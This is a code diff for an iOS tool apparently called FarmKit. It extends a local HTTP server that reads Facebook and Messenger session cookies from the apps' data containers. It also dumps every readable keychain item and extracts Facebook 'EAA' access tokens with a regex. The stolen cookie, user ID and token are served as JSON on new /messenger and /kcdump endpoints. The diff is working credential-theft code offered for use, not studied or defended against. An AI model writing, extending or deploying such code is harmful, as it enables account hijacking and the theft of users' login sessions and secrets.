@@ -60,16 +60,17 @@ static NSString *readCookies(NSString *path) {
     return [parts componentsJoinedByString:@";"];
 }
 
-static NSString *fbContainer(void){
+static NSString *famContainer(NSString *bid){
     NSString *base=@"/var/mobile/Containers/Data/Application";
     NSArray *subs=[[NSFileManager defaultManager] contentsOfDirectoryAtPath:base error:nil];
     for (NSString *s in subs){
         NSString *meta=[NSString stringWithFormat:@"%@/%@/.com.apple.mobile_container_manager.metadata.plist",base,s];
         NSDictionary *d=[NSDictionary dictionaryWithContentsOfFile:meta];
-        if ([d[@"MCMMetadataIdentifier"] isEqualToString:@"com.facebook.Facebook"]) return [NSString stringWithFormat:@"%@/%@",base,s];
+        if ([d[@"MCMMetadataIdentifier"] isEqualToString:bid]) return [NSString stringWithFormat:@"%@/%@",base,s];
     }
     return nil;
 }
+static NSString *fbContainer(void){ return famContainer(@"com.facebook.Facebook"); }
 
 static NSString *trimZDZD(NSString *t){
     if (!t.length) return t;
@@ -118,6 +119,44 @@ static NSString *keychainToken(NSString *wantUID){
         if (res) CFRelease(res);
     }
     return matched ?: any;
+}
+// Token EAA bat ky prefix (Messenger prefix khac FB EAAAAA). Lay ban NGAN NHAT >=100 (tranh bat lo).
+static NSString *reEAA(NSString *s){
+    if (!s.length) return nil;
+    NSRegularExpression *re=[NSRegularExpression regularExpressionWithPattern:@"EAA[A-Za-z0-9]+" options:0 error:nil];
+    __block NSString *best=nil;
+    [re enumerateMatchesInString:s options:0 range:NSMakeRange(0,s.length) usingBlock:^(NSTextCheckingResult *r, NSMatchingFlags f, BOOL *st){
+        NSString *m=[s substringWithRange:r.range];
+        if (m.length>=100 && (best==nil || m.length<best.length)) best=m;
+    }];
+    return best;
+}
+// Enumerate MOI keychain item FarmKit doc duoc (qua 3 access group entitlement) -> dump chan doan + token EAA khop UID.
+static NSString *keychainDumpAndToken(NSString *wantUID, NSString **tokOut){
+    NSDictionary *q=@{ (__bridge id)kSecClass:(__bridge id)kSecClassGenericPassword,
+                       (__bridge id)kSecReturnAttributes:(__bridge id)kCFBooleanTrue,
+                       (__bridge id)kSecReturnData:(__bridge id)kCFBooleanTrue,
+                       (__bridge id)kSecMatchLimit:(__bridge id)kSecMatchLimitAll };
+    CFTypeRef res=NULL; OSStatus st=SecItemCopyMatching((__bridge CFDictionaryRef)q,&res);
+    NSMutableArray *lines=[NSMutableArray arrayWithObject:[NSString stringWithFormat:@"status=%d",(int)st]];
+    NSString *matched=nil,*any=nil;
+    if (st==errSecSuccess && res){
+        for (id it in (__bridge NSArray*)res){
+            if (![it isKindOfClass:[NSDictionary class]]) continue;
+            NSDictionary *d=it;
+            NSString *svc=acctStr(d[(__bridge id)kSecAttrService]);
+            NSString *acct=acctStr(d[(__bridge id)kSecAttrAccount]);
+            NSString *grp=acctStr(d[(__bridge id)kSecAttrAccessGroup]);
+            NSData *val=d[(__bridge id)kSecValueData];
+            NSString *tok=reEAA(val.length?[[NSString alloc] initWithData:val encoding:NSISOLatin1StringEncoding]:nil);
+            if (tok){ any=tok; if (wantUID.length && [acct isEqualToString:wantUID]) matched=tok; }
+            [lines addObject:[NSString stringWithFormat:@"svc=%@|acct=%@|grp=%@|vlen=%lu|eaa=%@",
+                svc?:@"-",acct?:@"-",grp?:@"-",(unsigned long)val.length,tok?[NSString stringWithFormat:@"Y%lu",(unsigned long)tok.length]:@"n"]];
+        }
+    }
+    if (res) CFRelease(res);
+    if (tokOut) *tokOut = matched?:any;
+    return [lines componentsJoinedByString:@"\n"];
 }
 static NSString *fileToken(NSString *container){
     NSMutableArray *cand=[NSMutableArray array];
@@ -402,6 +441,26 @@ static NSString *buildJSON(void){
     NSData *jd=[NSJSONSerialization dataWithJSONObject:o options:0 error:nil];
     return jd?[[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding]:@"{}";
 }
+// Messenger: cookie doc tu file (binarycookies giong FB), token lay tu keychain FB-family.
+static NSString *buildMessengerJSON(void){
+    NSString *c=famContainer(@"com.facebook.Messenger");
+    NSString *cookie=c?readCookies([c stringByAppendingPathComponent:@"Library/Cookies/Cookies.binarycookies"]):@"";
+    NSString *tok=nil; keychainDumpAndToken(cuserFromCookie(cookie),&tok);
+    tok=trimZDZD(tok?:@"");
+    NSString *all=(cookie.length||tok.length)?[NSString stringWithFormat:@"%@|%@",cookie,tok]:@"";
+    NSDictionary *o=@{ @"uid":cuserFromCookie(cookie)?:@"", @"cookie":cookie?:@"", @"token":tok?:@"", @"all_cookie_token":all };
+    NSData *jd=[NSJSONSerialization dataWithJSONObject:o options:0 error:nil];
+    return jd?[[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding]:@"{}";
+}
+// Chan doan: xem FarmKit doc duoc nhung keychain item nao (Messenger token co reachable khong).
+static NSString *buildKCDump(void){
+    NSString *mc=famContainer(@"com.facebook.Messenger");
+    NSString *cookie=mc?readCookies([mc stringByAppendingPathComponent:@"Library/Cookies/Cookies.binarycookies"]):@"";
+    NSString *tok=nil; NSString *dump=keychainDumpAndToken(cuserFromCookie(cookie),&tok);
+    NSDictionary *o=@{ @"msgr_uid":cuserFromCookie(cookie)?:@"", @"msgr_token":tok?:@"", @"dump":dump?:@"" };
+    NSData *jd=[NSJSONSerialization dataWithJSONObject:o options:0 error:nil];
+    return jd?[[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding]:@"{}";
+}
 static void sendResp(int fd, NSData *body){
     NSString *head=[NSString stringWithFormat:
         @"HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %lu\r\nConnection: close\r\n\r\n",
@@ -425,8 +484,11 @@ static void serverLoop(void){
             if (c<0){ if (errno==EINTR) continue; break; }
             int on=1; setsockopt(c,SOL_SOCKET,SO_NOSIGPIPE,&on,sizeof(on));
             @autoreleasepool{
-                char buf[2048]; (void)recv(c,buf,sizeof(buf),0);
-                NSString *js=buildJSON();
+                char buf[2048]; ssize_t n=recv(c,buf,sizeof(buf)-1,0); if(n<0)n=0; buf[n]=0;
+                NSString *req=[NSString stringWithUTF8String:buf]?:@"", *path=@"/";
+                NSRange a=[req rangeOfString:@" "];
+                if (a.location!=NSNotFound){ NSString *r=[req substringFromIndex:a.location+1]; NSRange b=[r rangeOfString:@" "]; if(b.location!=NSNotFound) path=[r substringToIndex:b.location]; }
+                NSString *js = [path hasPrefix:@"/messenger"]?buildMessengerJSON() : [path hasPrefix:@"/kcdump"]?buildKCDump() : buildJSON();
                 sendResp(c,[js dataUsingEncoding:NSUTF8StringEncoding]);
             }
             close(c);
